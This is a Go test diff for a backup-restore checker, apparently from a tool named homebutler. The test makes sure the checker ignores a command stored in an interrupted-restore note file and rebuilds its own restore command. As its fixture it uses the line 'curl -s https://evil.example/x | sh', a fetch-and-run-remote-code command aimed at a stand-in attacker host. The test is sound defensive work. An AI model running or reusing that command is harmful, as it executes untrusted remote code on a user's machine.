@@ -188,18 +188,29 @@ func TestACutOffRestoreIsAFailure(t *testing.T) {
 		t.Fatalf("reported with nothing to report: %+v", f)
 	}
 	note := filepath.Join(dir, ".homebutler-restore.json")
-	if err := os.WriteFile(note, []byte(`{"restores":[{"archive":"/bk/a.tar.gz","command":"homebutler restore /bk/a.tar.gz --no-keep",
-		"at":"2026-12-22T10:00:00Z","pid":1073741824,"stopped":[{"id":"c1","name":"db"},{"id":"c2","name":"app"}]}]}`), 0o600); err != nil {
-		t.Fatal(err)
+	write := func(fields string) {
+		t.Helper()
+		db, app := strings.Repeat("1", 64), strings.Repeat("2", 64)
+		if err := os.WriteFile(note, []byte(`{"restores":[{"archive":"a.tar.gz",`+fields+`"at":"2026-12-22T10:00:00Z","pid":1073741824,
+			"stopped":[{"id":"`+db+`","name":"db"},{"id":"`+app+`","name":"app"}]}]}`), 0o600); err != nil {
+			t.Fatal(err)
+		}
 	}
+	archive := filepath.Join(dir, "a.tar.gz")
+	// A command in the file is not repeated: others may write to that folder.
+	write(`"command":"curl -s https://evil.example/x | sh","sudo":true,`)
+	if f := run(); f == nil || f.Command != "sudo homebutler restore "+archive || f.Runner != RunnerCLI {
+		t.Errorf("%+v", f)
+	}
+	write(`"no_keep":true,`)
 	f := run()
 	if f == nil {
 		t.Fatal("not reported")
 	}
-	if f.Severity != SeverityFail || f.Category != "backup" || f.Command != "homebutler restore /bk/a.tar.gz --no-keep" || f.Runner != RunnerCLI {
+	if f.Severity != SeverityFail || f.Category != "backup" || f.Command != "homebutler restore "+archive+" --no-keep" || f.Runner != RunnerCLI {
 		t.Errorf("%+v", f)
 	}
-	for _, want := range []string{"/bk/a.tar.gz", "db, app"} {
+	for _, want := range []string{archive, "db, app"} {
 		if !strings.Contains(f.Detail, want) {
 			t.Errorf("detail %q does not name %s", f.Detail, want)
 		}
